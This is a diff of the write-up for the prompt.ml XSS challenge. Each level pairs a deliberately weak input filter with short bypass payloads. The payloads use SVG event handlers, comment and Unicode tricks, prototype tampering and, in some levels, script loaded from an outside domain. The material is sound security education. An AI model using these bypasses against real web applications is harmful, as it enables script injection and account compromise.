@@ -1,23 +1,23 @@
 # prompt.ml
 
 A complex 16-Level XSS Challenge, held in summer 2014 (+1 Hidden Level)
-
-
+ 
+ 
 ## Rules
-* Call `prompt(1)` to win! 
+* Call `prompt(1)` to win!
 * Run the payload without user interaction
 * The payload must render in at least one of these browsers:
-
+ 
   - Chrome (Latest version)
   - Firefox (Latest version)
   - Internet Explorer 10 or 11
-
+ 
 * The shorter the payload the better it is!
-
-
+ 
+ 
 ## [Level 0]
 Level 0 is a basic warm-up that requires the user to simply inject active HTML executing `prompt(1)`. The magic is however hidden in the length of the submission. While most browsers allow to execute `prompt(1)` using 24 characters, some do allow for significantly less using an interesting trick on MSIE.
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -26,29 +26,29 @@ function escape(input) {
     return '<input type="text" value="' + input + '">';
 }
 ```
-
+ 
 ### Solutions
-
+ 
 ```html
 "><svg/onload=prompt(1)>
 ```
 SVG is always good for a short and crisp attack vector. This solution works with **24 characters** and was found by an overwhelming amount of participants.
-
+ 
 ```html
 "onresize=prompt(1)>
 ```
 Not too well-known is however, that MSIE, once loaded in IE10 document mode, fires `resize`-events for almost anything in the markup tree. This allows for another shortening, down to **20 characters**.
-
+ 
 ### Background Info
 
 The `resize`-event is special on MSIE 10 and older - but not on MSIE 11. What makes it special is the fact that it fires for most HTML elements without any user interaction. While useless in most cases, it makes this event particularly interesting for very short XSS vectors as it allows turning attribute-injections into XSS without user interaction. At least on MSIE10 and older.
-
+ 
 More info: http://msdn.microsoft.com/en-us/library/ie/ms536959%28v=vs.85%29.aspx
-
+ 
 ## [Level 1]
-
+ 
 Level 1 requires to bypass a simple stripping mechanism borrowed from ExtJS library. The simple regular expression can be bypassed simply by removing the trailing `>` character. Furthermore, to force the browser to render the attack vector, it is required a trailing space or a line break. The shortest solution is **22 characters** in length and is working in all tested browsers.
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -56,30 +56,30 @@ function escape(input) {
     // Ext.util.Format.stripTags
     var stripTagsRE = /<\/?[^>]+>/gi;
     input = input.replace(stripTagsRE, '');
-
+ 
     return '<article>' + input + '</article>';
 }
 ```
-
+ 
 ### Solutions
 ```html
 <svg/onload=prompt(1) 
 ```
-
+ 
 ### Background Info
 
-Nothing special here, just standard features that make for a good and short vector. 
-
+Nothing special here, just standard features that make for a good and short vector.
+ 
 ## [Level 2]
-
-Level 2 introduces an interesting filter: *all open parenthesis and equal signs are blocked*. 
-
+ 
+Level 2 introduces an interesting filter: all open parenthesis and equal signs are blocked.
+ 
 ### Code
 ```javascript
 function escape(input) {
     //                      v-- frowny face
     input = input.replace(/[=(]/g, '');
-
+ 
     // ok seriously, disallows equal signs and open parenthesis
     return input;
 }
@@ -89,39 +89,39 @@ FF and MSIE shortest solution (**29 chars**):
 ```html
 <svg><script>prompt&#40;1)<b>
 ```
-
-The previous vector does not work in Chrome because it requires the script closing tag.  
+ 
+The previous vector does not work in Chrome because it requires the script closing tag.   
 The shortest solution is (**35 chars**):
 ```html
 <svg><script>prompt&#40;1)</script>
 ```
-
+ 
 ### Background Info
 
 The magic of this level's solution is once again caused by SVG. This time not only because it is useful to shorten the attack vector but also due to its XML-ish nature. This means that once we use entities inside an SVG's `<script>` element (or any other CDATA element), they will be parsed as if they were used in canonical representation. Therefore, to bypass the filter, the solution is to call `prompt(1)` with the open parenthesis char `(` encoded, i.e. `&#x28` or even shorter `&#40`. One can also use `&lpar;` of course.
-
+ 
 ## [Level 3]
-
+ 
 Level 3 requires to break out the input from an HTML comment structure. It'd be easy if it were not for a tricky limitation that blocks all potential ending comment delimeters respective to what the [HTML Specifications] defines:
-
+ 
 > "...  the comment must be ended by the three character sequence U+002D HYPHEN-MINUS, U+002D HYPHEN-MINUS, U+003E GREATER-THAN SIGN (-->)."
-
-But, as it was first noted in 2012, HTML5 comments are a litte bit special. Not only `-->` but also the character sequence `--!>` is valid to close comments and thereby it possible to bypass this filter as well.
-
-
+ 
+But, as it was first noted in 2012, HTML5 comments are a little bit special. Not only `-->` but also the character sequence `--!>` is valid to close comments and thereby it possible to bypass this filter as well.
+ 
+ 
 ### Code
 ```javascript
 function escape(input) {
     // filter potential comment end delimiters
     input = input.replace(/->/g, '_');
-
+ 
     // comment the input to avoid script execution
     return '<!-- ' + input + ' -->';
 }
 ```
-
+ 
 ### Solutions
-
+ 
 This **25 characters** length solution works in all browsers:
 ```html
 --!><svg/onload=prompt(1)
@@ -130,17 +130,17 @@ This **25 characters** length solution works in all browsers:
 ### Background Info
 
 Comments are special in almost any language. This does not exclude HTML of course:
-
+ 
 [HTML Specifications]: http://www.whatwg.org/specs/web-apps/current-work/multipage/syntax.html#comments
 [Mention of this behavior]: https://twitter.com/0x6D6172696F/status/240028495042981888
-
-
+ 
+ 
 ## [Level 4]
-
-Level 4 requires us to bypass the regular expression to submit an external request to execute the JavaScript. However the fundamental problem with the escape function is that it decodes the user supplied input by using `decodeURIComponent` function. In this case we can trick the browser into believing that the prompt.ml part belongs to the basic authentication part of the URL i.e. `http://user:password/@attacker.com` by supplying `%2f` which would be decoded to `/` because of the `decodeURIComponent` function hence the complete url will become **http://prompt.ml%2f@attacker.com**. 
-
-Note: The shorter the domain you own (or borrow), the shorter is the solution. Go capitalism! 
-
+ 
+Level 4 requires us to bypass the regular expression to submit an external request to execute the JavaScript. However the fundamental problem with the escape function is that it decodes the user supplied input by using `decodeURIComponent` function. In this case we can trick the browser into believing that the prompt.ml part belongs to the basic authentication part of the URL i.e. `http://user:password/@attacker.com` by supplying `%2f` which would be decoded to `/` because of the `decodeURIComponent` function hence the complete url will become **http://prompt.ml%2f@attacker.com**.
+ 
+Note: The shorter the domain you own (or borrow), the shorter is the solution. Go capitalism!
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -155,41 +155,41 @@ function escape(input) {
     }
 }
 ```
-
+ 
 ### Solutions
-
+ 
 The following solution is *21 characters* length but the record is **17 characters** that means a two characters domain for the *attacker*.
 ```
 //prompt.ml%2f@ᄒ.ws/✌
 ```
-
+ 
 The trick to solve the level with 17 characters only lies hidden in a transformation behavior some browsers apply when converting Unicode characters to URLs. A certain range of characters resolves to three other characters of which one is a dot - the dot we need for the URL. The following vectors uses the domain *14.rs* that can be expressed by two characters only. One for the sequence *14.* and one for the sequence *rs*:
 ```
 //prompt.ml%2f@⒕₨
 ```
-
+ 
 ### Background Info
-
+ 
 While the first part of the solution for this level is easy to find, using protocol relative URLs and incomplete HTTP Basic Authentication, the Unicode trick was the hard part. As can be seen, the ways how browsers treat Unicode in URLs and especially domains is quirky and offers a large playground for attacks and obfuscation.
-
+ 
 ## [Level 5]
+ 
+In level 5 we have to bypass a regular expression that attempts to block event handlers and the closing bracket ">" so that we cannot close the existing input tag to execute JavaScript. The good thing here is that we can easily escape the current attribute. Another fundamental problem with the regular expression is that it fails to handle multi-line input.
 
-In level 5 we have to bypass a regular expression that attempts to block event handlers and the closing bracket ">" so that we cannot close the existing input tag to execute JavaScript. The good thing here is that we can easily escape the current attribute. Another fundamental problem with the regular expression is that it fails to handle multi-line input. 
-
-So we can inject an event handler followed by a new line and then execute arbitrary JavaScript. Note that we cannot use `autofocus` keyword as its being filtered out. However, we could still use `onresize` event in IE. 
-
-
+So we can inject an event handler followed by a new line and then execute arbitrary JavaScript. Note that we cannot use `autofocus` keyword as its being filtered out. However, we could still use `onresize` event in MSIE.
+ 
+ 
 ### Code
 ```javascript
 function escape(input) {
     // apply strict filter rules of level 0
     // filter ">" and event handlers
     input = input.replace(/>|on.+?=|focus/gi, '_');
-
+ 
     return '<input value="' + input + '" type="text">';
 }
 ```
-
+ 
 ### Solutions
 
 One way to do it is to trick the element into thinking it's an image-input. We simply reset the `type`, assign a `src` and then use an error handler:
@@ -201,22 +201,22 @@ src=x"onerror
 ```
 
 But as we already learned, in MSIE we can use `onresize` and things will smoothly get much shorter.
-
+ 
 ```html
 "onresize
 ="prompt(1)
 ```
-
+ 
 ### Background Info
 
-Nothing too special here. Just keep in mind: Sometimes, by turning an input into an image-inout, we can turn a hard-to exploit XSS vulnerability into something that executes without user interaction. Think `type="hidden"` for example.
-
+Nothing too special here. Just keep in mind: Sometimes, by turning an input into an image-input, we can turn a hard-to exploit XSS vulnerability into something that executes without user interaction. Think `type="hidden"` for example.
+ 
 ## [Level 6]
-
+ 
 In level 6, the regular expression in place tries forbid the use of the strings `javascript`, `vbscript` as well as data URIs to prevent us to executing any JavaScript.
-
+ 
 However, the problem is that the allows us to create our own inputs which could use to clobber the form's `action` property. Because of the DOM clobbering, `document.forms[0].action` will return our newly created input field instead of the actual `action` attribute and hence allows us to execute our JavaScript.
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -227,17 +227,17 @@ function escape(input) {
         var segments = input.split('#');
         var formURL = segments[0];
         var formData = JSON.parse(segments[1]);
-
+ 
         var form = document.createElement('form');
         form.action = formURL;
         form.method = 'post';
-
+ 
         for (var i in formData) {
             var input = form.appendChild(document.createElement('input'));
             input.name = i;
             input.setAttribute('value', formData[i]);
         }
-
+ 
         return form.outerHTML + '                         \n\
 <script>                                                  \n\
     // forbid javascript: or vbscript: and data: stuff    \n\
@@ -252,38 +252,38 @@ function escape(input) {
     }
 }
 ```
-
+ 
 ### Solutions
-
-The following would be a **33 chars** solution: 
-
+ 
+The following would be a **33 chars** solution:
+ 
 ```
 javascript:prompt(1)#{"action":1}
 ```
 However, it could be shortened for MSIE by using VBScript, which leads us to **29 chars** solution.
-
+ 
 ```
 vbscript:prompt(1)#{"action":1}
 ```
-
+ 
 ### Background Info
 
-DOM Clobbering can strike in various situations and is, in case a user can influence a website's HTML, hard to tackle. Most problemtaic here are two groups of attributes: `name`-attributes and `ID`-attributes. Depending on which HTML they are being used with, an attacker can overwrite properties, disable functions and influence javaScript business logic. The best way to get around this is not to allow `name`- and `ID`-attributes in user controlled HTML content.
-
+DOM Clobbering can strike in various situations and is, in case a user can influence a website's HTML, hard to tackle. Most problematic here are two groups of attributes: `name`-attributes and `ID`-attributes. Depending on which HTML they are being used with, an attacker can overwrite properties, disable functions and influence JavaScript business logic. The best way to get around this is not to allow `name`- and `ID`-attributes in user controlled HTML content.
+ 
 ## [Level 7]
-
+ 
 In Level 7, the input is split to segments separated by the **#** character. Each segment is stripped to a maximum length of 12 characters, and then warped by a `<p>` element.
-
+ 
 The trick here is to use the first segment to close the `<p>` tag and then start our own tag (in this case `<svg`). Afterwards, we open an attribute to contain the "junk" that will be placed between the first and second segments.
-
+ 
 In the second segment, we close our junk attribute, and open our event ("onload"), then we use a JS comment (/*) to contain the junk that will be placed between the second and third segment. In the third segment we close the JS comment, and finally call our precious `prompt(1)`.
-
+ 
 ```html
 <p class="comment" title=""><svg/a="></p>
 <p class="comment" title=""onload='/*"></p>
 <p class="comment" title="*/prompt(1)'"></p>
 ```
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -295,26 +295,26 @@ function escape(input) {
     }).join('\n');
 }
 ```
-
+ 
 ### Solutions
-
-The following is a **34 chars** solution: 
-
+ 
+The following is a **34 chars** solution:
+ 
 ```
 "><svg/a=#"onload='/*#*/prompt(1)'
 ```
-
+ 
 ### Background Info
 
-None so far, this level was a classic puzzle challenge and no browser quirks were used here. 
-
+None so far, this level was a classic puzzle challenge and no browser quirks were used here.
+ 
 ## [Level 8]
-
-There are two challenges to be solved in level 8. The first is to use a valid JavaScript line separator and the second is to find an alternative way to comment out code. As one may notice from the code, the characters `\r\n` are filtered out. However, the following chars are also treated as a valid line separators in JavaScript: 
-
-**[Line Separator]** - `\u2028`  
-**[Paragraph Separator]** - `\u2029`  
-
+ 
+There are two challenges to be solved in level 8. The first is to use a valid JavaScript line separator and the second is to find an alternative way to comment out code. As one may notice from the code, the characters `\r\n` are filtered out. However, the following chars are also treated as a valid line separators in JavaScript:
+ 
+**[Line Separator]** - `\u2028`
+**[Paragraph Separator]** - `\u2029`
+ 
 Injecting [Line Separator] character returns the following output:
 ```
 <script>
@@ -322,9 +322,9 @@ Injecting [Line Separator] character returns the following output:
 prompt(1)");
 </script>
 ```
-
+ 
 The next challenge here is to comment out `")` associated with `prompt(1)` so that the JavaScript can be executed. However, `/` and `<` are being filtered out. According to the following spec - http://javascript.spec.whatwg.org/#comment-syntax, `-->` could also be used for commenting and this solves the second problem too. This forms the following syntax which indeed solves the challenge:
-
+ 
 ```
 <script>
 // console.log("
@@ -332,40 +332,42 @@ prompt(1)
 -->");
 </script>
 ```
-
+ 
 ### Code
 ```javascript
 function escape(input) {
     // prevent input from getting out of comment
     // strip off line-breaks and stuff
     input = input.replace(/[\r\n</"]/g, '');
-
+ 
     return '                                \n\
 <script>                                    \n\
     // console.log("' + input + '");        \n\
 </script> ';
 }
 ```
-
+ 
 ### Solutions
-
+ 
 This solution is **14 characters** length and is valid in Chrome and FF.
 
 ```javascript
 [\u2028]prompt(1)[\u2028]-->
 ```
-
+ 
 ### Background Info
 
-The special part here is that in JavaScript, the regex to catch newlines doesn't match the Unicode versions thereof. However, the Unicode representation does function properly as a valid like and paragraph separator.
-
+The special part here is that in JavaScript, the regular expression to catch newlines doesn't match the Unicode versions thereof. However, the Unicode representation does function properly as a valid like and paragraph separator.
+ 
 [Line Separator]: http://codepoints.net/U+2028
 [Paragraph Separator]: http://codepoints.net/U+2029
-
+ 
 Oh, and we can use HTML comments in JavaScript because... because browsers.
-
+ 
 ## [Level 9]
 
+Level 9 was easy to solve initially but spice to shorten down bit by bit. In essence, the problem in this level is that we cannot use the combination of word-characters (`a-Z`) when preceded by a lesser-than (`<`).
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -373,20 +375,28 @@ function escape(input) {
     input = input.replace(/<([a-zA-Z])/g, '<_$1');
     // use all-caps for heading
     input = input.toUpperCase();
-
+ 
     // sample input: you shall not pass! => YOU SHALL NOT PASS!
     return '<h1>' + input + '</h1>';
 }
 ```
-
+ 
 ### Solutions
 
+The following solution, **23 characters** in length, uses the URL trick shown in solution 4 and abuses the fact, that browsers tend to convert certain Unicode characters to ASCII upon using `toUppercase()`.
+
+```html
+<ſvg><ſcript/href=//⒕₨>
+```
+ 
 ### Background Info
 
+The special part here is the transformation behavior. Not all Unicode characters have matching representations when casted to capitals - so browsers often tend to simply take a look-alike, best-fit mapping ASCII character instead. There's a fairly large range of characters with this behavior and all browsers do it a bit differently.  
+ 
 ## [Level 10]
-
-Level 10 is one of the easier to solve levels of this challenge. There are two regexes to bypass: the first removes all the occurrences of `prompt` keyword, while the second removes all single quotes `'`. To bypass the first regex is enough a single quote to split `prompt` keyword to `pr'ompt`, this clearly is not a valid JavaScript instruction but no panic the second regex will remove the intruder character `'` giving back a valid attack vector!   
-
+ 
+Level 10 is one of the easier to solve levels of this challenge. There are two regular expressions to bypass: the first removes all the occurrences of `prompt` keyword, while the second removes all single quotes `'`. To bypass the first regular expression is enough a single quote to split `prompt` keyword to `pr'ompt`, this clearly is not a valid JavaScript instruction but no panic the second regular expression will remove the intruder character `'` giving back a valid attack vector!    
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -394,13 +404,13 @@ function escape(input) {
     input = encodeURIComponent(input).replace(/prompt/g, 'alert');
     // ┬──┬ ﻿ノ( ゜-゜ノ) chill out bro
     input = input.replace(/'/g, '');
-
+ 
     // (╯°□°）╯︵ /(.□. \）DONT FLIP ME BRO
     return '<script>' + input + '</script> ';
 }
 ```
-
-
+ 
+ 
 ### Solutions
 This is a *universal*, **10 characters** length, solution:
 ```javascript
@@ -408,19 +418,19 @@ p'rompt(1)
 ```
 ### Background Info
 
-None so far, this level was a classic puzzle challenge and no browser quirks were used here. 
-
+None so far, this level was a classic puzzle challenge and no browser quirks were used here.  
+ 
 ## [Level 11]
-
+ 
 ### Code
 ```javascript
 function escape(input) {
     // name should not contain special characters
     var memberName = input.replace(/[[|\s+*/\\<>&^:;=~!%-]/g, '');
-
+ 
     // data to be parsed as JSON
     var dataString = '{"action":"login","message":"Welcome back, ' + memberName + '."}';
-
+ 
     // directly "parse" data in script context
     return '                                \n\
 <script>                                    \n\
@@ -430,44 +440,40 @@ function escape(input) {
 </script> ';
 }
 ```
-
+ 
 ### Solutions
-
+ 
 ### Background Info
-
+ 
 ## [Level 12]
-Level 12 is similar to Level 10 with regexes inverted, not easy as the previous one but with nice tricks.  
-The first real challenge is to bypass the `encodeURIComponent` instruction. 
-Using this function, all URI component characters like `/`, `=`, `?`, etc. are URL encoded and therefore most of attack vectors are no longer usable.  
-Anyway, dots and parentheses aren't URI special characters and they are good to create a working attack vector using the magic JavaScript function: `toString()`.  
-
-What many people ignore is that besides converting a number to string, `toString()` has an optional parameter: the **radix** `toString(radix)`. 
-This parameter allows to represent numeric values in different bases, from Binary (2) to Base36.  
-
-So the idea is: if we find a Base *large* enough to contain all characters required, we can encode our string to a number and then `eval` the result of the conversion (number > string).  
-
-So for example:  
-string `prompt` is equivalent to `1558153217` in Base36:
-* *NOTE:* `parseInt()` is the dual of `toString()`
-```javascript 
+Level 12 is similar to level 10 but the regular expressions used for filtering are different. The first real challenge is to deal with the `encodeURIComponent` instruction. Using this function, characters like `/`, `=`, `?`, etc. are getting URL encoded and therefore most of attack vectors are no longer usable. Anyway, dots and parentheses aren't encoded and they are good to create a working attack vector using the JavaScript function `toString()`.
+ 
+What's often overseen is that besides converting a number to string, `toString()` has an optional parameter: the **radix** `toString(radix)`. This parameter allows to represent numeric values in different bases, from binary (radix 2) to Base36.
+ 
+So the idea is: if we find a base that is *large* enough to contain all characters required, we can encode our string to a number and then `eval` the result of the conversion (number > string).
+ 
+Let's have a look at an example: The string `prompt` is equivalent to `1558153217` in Base36:
+ 
+```javascript
 parseInt("prompt",36); //1558153217
 ```
-
-Consequently, a first valid attack vector is this long (105 chars) and **ugly** vector, where in addition to `prompt` string we concat `(1)` in order to eval properly the function:
+ 
+Consequently, a first valid attack vector is this long vector (105 chars) , where in addition to `prompt` string we concat `(1)` in order to eval properly:
+ 
 ```javascript
 eval((1558153217).toString(36).concat(String.fromCharCode(40)).concat(1).concat(String.fromCharCode(41)))
 ```
-
+ 
 **Improvements**:
+ 
 * We can put the `(1)` section just after closing the eval call, saving a bunch of chars:
   *  `eval((1558153217).toString(36))(1)`
 * A character can be saved calling `toString` as follow:
   +  `eval(1558153217..toString(36))(1)`
-* Another character can be saved using a different radix. Instead of Base36 it's enough Base30 to cover the space of character required. 
-In fact, in Base30 the `t` is the latest Latin letter representable:
+* Another character can be saved using a different radix. Instead of Base36 it's enough to use Base30 to cover the range of characters required. In fact, in Base30 the `t` is the last Latin letter that is representable:
   +  `eval(630038579..toString(30))(1)`
-
-
+ 
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -475,21 +481,21 @@ function escape(input) {
     input = encodeURIComponent(input).replace(/'/g, '');
     // table flips you!
     input = input.replace(/prompt/g, 'alert');
-
+ 
     // ノ┬─┬ノ ︵ ( \o°o)\
     return '<script>' + input + '</script> ';
 }
 ```
-
+ 
 ### Solutions
 Both solutions are **32 character length** and works in all browsers:
-
+ 
 ```javascript
 eval(630038579..toString(30))(1)
-
+ 
 // Hexadecimal alternative (630038579 == 0x258da033):
 eval(0x258da033.toString(30))(1)
-
+ 
 ```
 
 A sneaky way to get the prompt to execute is however to simply solve the level using brute-force. This can be done by looping over top and blindly executing anything. Eventually, the loop will hit the prompt functions whilst iterating over top, execute it and the level is solved:
@@ -497,35 +503,34 @@ A sneaky way to get the prompt to execute is however to simply solve the level u
 ```javascript
 for((i)in(top))eval(i)(1) #FIXME
 ```
-
+ 
 ### Background Info
 
 Interesting with the brute-force solution is the lack of "fatal errors" being thrown. Despite the code clearly yielding exceptions when executed in a normal window, it does not when being executed in the context of an Iframe.
-
+ 
 ## [Level 13]
-
-Level 13 requires a couple of interesting tricks, one of which will be useful for the hidden level. The main goal of this level is to tamper a JSON object (`config`) with a special key (`source`) bypassing a bunch of limitations.
-
-Analyzing the code, there's no way to inject any attack vector within `source`, the only hope is in the `__proto__` property of `Object.prototype`. 
-A [**deprecated** property] that is still present in Firefox and Chrome. 
-
-The idea is to *redefine* the `source` value and use some filters against themselves, yeah mad but awesome!  
-To do this, we must remind some main rules:
-* there **must** be only one `source` key
-* the `source` key **must** have a valid value otherwise will be removed:
-  * 
+ 
+Level 13 requires a couple of interesting tricks, one of which will also be useful for the hidden level. The main goal of this level is to tamper with a JSON object (`config`) with a special key (`source`) and bypassing a bunch of limitations. Note: We have to manage to get the payload through `JSON.parse()`. Which is not easy and prohibits anything active and dangerous.
+ 
+Analyzing the code, there's no way to inject any attack vector within `source`, the only hope is in the `__proto__` property of `Object.prototype`. A [**deprecated** property] that is still present in all modern browsers.
+ 
+The idea is to *redefine* the `source` value and use some filters against themselves, yeah mad but awesome! To do this, we must remind some main rules:
+ 
+* There **must** be only one `source` key
+* The `source` key **must** have a valid value otherwise will be removed:
+  *  
   ```javascript
   // forbit invalid image source
   if (/[^\w:\/.]/.test(config.source)) {
       delete config.source;
   }
   ```
-
+ 
 So, if we provide an object like this:
 ```javascript
 {"source":"_-_invalid-URL_-_","__proto__":{"source":"my_evil_payload"}}`
 ```
-
+ 
 we have a valid object with two keys: `source` and `__proto__`.
 ```javascript
 config = {
@@ -535,10 +540,10 @@ config = {
     }
 }
 ```
+ 
+Now the interesting part. We said that the 2nd rule requires a valid image source, but the one provided is not valid (`_-_invalid-URL_-_`) and thus
+we triggered the `delete` instruction: `delete config.source;`. Awesome! That's is what we were looking for. At this point the `config` object is as follows:
 
-Now the interesting part. We said that the 2nd rule wants a valid image source, but the one provided is not valid (`_-_invalid-URL_-_`) and thus
-we triggered the delete instruction: `delete config.source;`. Awesome! That's is what we were looking for.  
-At this point the `config` object is as follow:
 ```javascript
 config = {
     "__proto__": {
@@ -546,38 +551,37 @@ config = {
     }
 }
 ```
-This means that we have a new getter for `source`!  
-In fact, `config.source` is equal to `config.__proto__.source`, this because `__proto__` is an accessor property (getter/setter function).
-
-Ok, we have a way to inject our attack vector within `source`, but now the problem is this rule:
+This means that we have a new getter for `source`! In fact, `config.source` is equal to `config.__proto__.source`, this because `__proto__` is an accessor property (getter/setter function). Now we have a way to inject our attack vector within `source`, but now the problem is this rule:
+ 
 ```javascript
 var source = config.source.replace(/"/g, '');
 ```
-
-if we cannot inject a `"` character we still cannot break the injection point:
+ 
+If we cannot inject a `"` character we still cannot break the injection point:
+ 
 ```html
 <img src="{{source}}">;
-``` 
-
-We need another trick .. say hello to **String.replace()**!  
-Yes, many people don't know that the `replace` method accepts some **[Special replacement patterns]**. 
+```
+ 
+We need another trick .. say hello to **String.replace()**! It's not commonly known that the `replace` method accepts some **[Special replacement patterns]**.  
 This is what we need:
+ 
 ```
- $`   | Inserts the portion of the string that follows the matched substringe 
+ $`   | Inserts the portion of the string that follows the matched substring 
 ```
-
-So, injecting: 
+ 
+So, injecting the following...
+ 
 ```javascript
 {"source":"_-_invalid-URL_-_","__proto__":{"source":"$`onerror=prompt(1)>"}}
 ```
-we'll have a working payload!
+... will give us working payload without even using the double-quote!
  
-
 ### Code
 ```javascript
 function escape(input) {
     // extend method from Underscore library
-    // _.extend(destination, *sources) 
+    // _.extend(destination, *sources)
     function extend(obj) {
         var source, prop;
         for (var i = 1, length = arguments.length; i < length; i++) {
@@ -609,43 +613,42 @@ function escape(input) {
     }
 }
 ```
-
-
+ 
 ### Solutions
-This solution is **59 characters** length and works in Firefox and Chrome.
+ 
+This solution is **59 characters** length and works in all modern browsers including IE11.
+
 ```javascript
 {"source":{},"__proto__":{"source":"$`onerror=prompt(1)>"}}
-
+ 
 ```
 ### Background Info
 
-The magic of tis level was in its exotic requirements. We needed to create a proiperty that cannot be deleted and then work with characters we cannot use. Both `__proto__` and the additonal `String.replace()` features are not overly well-known and inviting for further investigation.
-
+The magic of this level was in its exotic requirements. We needed to create a property that cannot be deleted and then work with characters we cannot use. Both `__proto__` and the additional `String.replace()` features are not overly well-known and inviting for further investigation.
+ 
 [**deprecated** property]: https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/Object/proto
 [Special replacement patterns]: https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/String/replace#Description
-
-
+ 
+ 
 ## [Level 14]
-
+ 
 In level 14 we must get across a few restrictions:
-
+ 
 * The code to be executed must work despite being all capitals. Everything is being capitalized no matter what.
 * You can’t load anything from any URI scheme except for: `data:`
 * The characters \, &, and % are blocked, so you can’t hide the lower case xss in hex / decimal encoding (`&#00;`, `\x00`, `%00`, etc..)
-
-One solution working in Firefox is to use the data scheme and hide the payload in base64. 
-This will work because FF accepts "BASE64" as an encoding definition (compared to other browsers that require "base64" in lower case). 
-
-The remaining challenge is to craft a payload that will be represented upper case chars of base64. 
-This can be achieved by using an upper case payload. for example, the following payload:
-
+ 
+One solution working in Firefox is to use the data scheme and hide the payload in base64. This will work because FF accepts "BASE64" as an encoding definition (compared to other browsers that require "base64" in lower case).
+ 
+The remaining challenge is to craft a payload that will be represented upper case chars of base64. This can be achieved by using an upper case payload. for example, the following payload:
+ 
 ```html
   <SCRIPT /
-SRC	 =HTTPS:PMT1.ML>	</SCRIPT	<>
+SRC     =HTTPS:PMT1.ML>    </SCRIPT    <>
 ```
-
+ 
 Translates to: `ICA8U0NSSVBUIC8KU1JDCSA9SFRUUFM6UE1UMS5NTD4JPC9TQ1JJUFQJPD4=`
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -658,16 +661,15 @@ function escape(input) {
     input = input.replace(/\/\/|\w+:/g, 'data:');
     // miscellaneous filtering
     input = input.replace(/[\\&+%\s]|vbs/gi, '_');
-
+ 
     return '<img src="' + input + '">';
 }
 ```
-
-
+ 
 ### Solutions
-
+ 
 The following is a **94 chars** solution for FF:
-
+ 
 ```
 "><IFRAME/SRC="x:text/html;base64,ICA8U0NSSVBUIC8KU1JDCSA9SFRUUFM6UE1UMS5NTD4JPC9TQ1JJUFQJPD4=
 ```
@@ -677,26 +679,26 @@ It is however possible to go even further and create a solution that requires si
 ```
 "><ſvg><ſcript/ſrc=/〳⒕₨> #FIXME
 ```
-
+ 
 ### Background Info
-
+ 
 ## [Level 15]
-
+ 
 Like Level 7, also here the input is split into segments separated by the # char.
-
+ 
 Each segment is stripped to a maximum length of 15 chars, and warped in a `<p>` tag.
-
-The key difference is that unlike Level 7, it's not possible to use the `/*` JS comments, and quotes will be cut due to the "data-comment" attribute which is added to each segment. 
-
+ 
+The key difference is that unlike Level 7, it's not possible to use the `/*` JS comments, and quotes will be cut due to the "data-comment" attribute which is added to each segment.  
+ 
 A Trick we can use here, is to use HTML comments `<!--` in a `<svg>` tag to hide the "junk"
-
+ 
 ```html
 <p class="comment" title=""><svg><!--" data-comment='{"id":0}'></p>
 <p class="comment" title="--><script><!--" data-comment='{"id":1}'></p>
 <p class="comment" title="-->prompt(1<!--" data-comment='{"id":2}'></p>
 <p class="comment" title="-->)</script>" data-comment='{"id":3}'></p>
 ```
-
+ 
 ### Code
 ```javascript
 function escape(input) {
@@ -704,40 +706,50 @@ function escape(input) {
     input = input.replace(/\*/g, '');
     // pass in something like dog#cat#bird#mouse...
     var segments = input.split('#');
-
+ 
     return segments.map(function(title, index) {
         // title can only contain 15 characters
         return '<p class="comment" title="' + title.slice(0, 15) + '" data-comment=\'{"id":' + index + '}\'></p>';
     }).join('\n');
 }
 ```
-
+ 
 ### Solutions
-
-The following is a universal **57 chars** solution:
-
-```
+ 
+The following is a universal **57 character** solution:
+ 
+```html
 "><svg><!--#--><script><!--#-->prompt(1<!--#-->)</script>
 ```
-
-In FF and MSIE, the closing `</script>` is not required, which leads to a **42 chars** solution:
-
-```
+ 
+In FF and MSIE, the closing `</script>` is not required, which leads to a **42 character** solution:
+ 
+```html
 "><svg><!--#--><script><!--#-->prompt(1)</
 ```
 
+In latest FF Aurora builds, we can also use the following **35 character** solution - thanks to the newly introduced feature called "Template Strings":
+
+```html
+"><script>`#${prompt(1)}#`</script>
+```
+ 
 ### Background Info
 
+No additional background info here, the challenge is a classic puzzle. The shortest vector however is interesting as it uses ECMA Script 6 as a shortcut. This however only works in latest Firefox Aurora builds.
+ 
 ## [Hidden Level]
 
+The hidden level imposes a seemingly impossible challenge. Execute code inside a condition that is false. Execute code that is not being reached. Well, how is that possible? We'll see right below.
+ 
 ### Code
 ```javascript
 function escape(input) {
     // WORLD -1
-
+ 
     // strip off certain characters from breaking conditional statement
     input = input.replace(/[}<]/g, '');
-
+ 
     return '                                                     \n\
 <script>                                                         \n\
     if (history.length > 1337) {                                 \n\
@@ -749,14 +761,15 @@ function escape(input) {
     '.replace('{{injection}}', input);
 }
 ```
-
+ 
 ### Solutions
 
+ 
 ### Background Info
 
-
-
-
+Three tricks are required to solve this challenge - the already mentioned magic possible with `String.replace()`, the fact that some browsers parse functions early and thereby even if they are nested inside unreachable code branches and lastly, that the length property of a function often points to its number of arguments. So all that needs to be done is using many many arguments... so there's 1337 of them.   
+ 
+ 
 [Level 0]: http://prompt.ml/0
 [Level 1]: http://prompt.ml/1
 [Level 2]: http://prompt.ml/2
@@ -774,10 +787,10 @@ function escape(input) {
 [Level 14]: http://prompt.ml/14
 [Level 15]: http://prompt.ml/15
 [Hidden Level]: http://prompt.ml/-1
-
-
-
-
-
-
+ 
+ 
+ 
+ 
+ 
+ 
 
